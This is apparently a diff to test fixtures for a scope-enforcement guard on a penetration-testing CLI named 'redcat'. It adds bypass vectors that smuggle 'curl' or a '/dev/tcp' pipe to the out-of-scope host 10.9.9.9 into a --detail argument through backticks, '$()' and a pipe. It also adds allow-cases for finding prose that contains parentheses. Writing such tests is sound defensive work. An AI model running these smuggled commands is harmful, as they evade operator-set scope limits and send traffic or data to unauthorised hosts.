@@ -37,6 +37,10 @@ VECTORS = [
      "redcat findings --add --detail x; curl http://10.9.9.9/"),
     ("prose exemption substituted", "realistic",
      "redcat findings --add --detail \"$(curl http://10.9.9.9/)\""),
+    ("prose exemption backticked", "realistic",
+     "redcat findings --add --detail \"`curl http://10.9.9.9/`\""),
+    ("prose exemption, operator outside the prose", "realistic",
+     "redcat findings --add --detail x | tee /dev/tcp/10.9.9.9/80"),
     ("not a record subcommand", "realistic", "redcat run --detail 10.9.9.9"),
     ("shell variable",      "realistic", "H=10.9.9.9; curl http://$H/loot"),
     ("command substitution","realistic", "curl http://$(echo 10.9.9.9)/loot"),
@@ -80,6 +84,15 @@ MUST_ALLOW = [
     ("finding describes a leak",
      'redcat findings --add --evidence 12 --target-host 10.10.11.42 '
      '--detail "the DC named 10.9.9.9 and 192.168.37.1 as its own interfaces"'),
+    # Prose contains parentheses. The first version of this exemption treated any
+    # of ";&|<>`$(" anywhere as a second command, so a finding whose --detail read
+    # "DC01 denies NTLM outright (SMB2 session setup)" was blocked OUT OF SCOPE on
+    # the very addresses it was describing.
+    ("finding prose with parentheses",
+     'redcat findings --add --evidence 340 --target-host 10.10.11.42 '
+     '--title "ServerAlive2 discloses every network it is attached to" '
+     '--detail "DC01 denies NTLM outright (SMB2 session setup, auth level 2) and '
+     'leaks 10.9.9.9 plus 192.168.37.1 as its own interfaces"'),
     ("assessment prose",
      'redcat findings --assess --rationale "10.9.9.9 appeared in the DCOM tower list"'),
     # text that only LOOKS like an address, and DNS grammar. Ratcheted because each
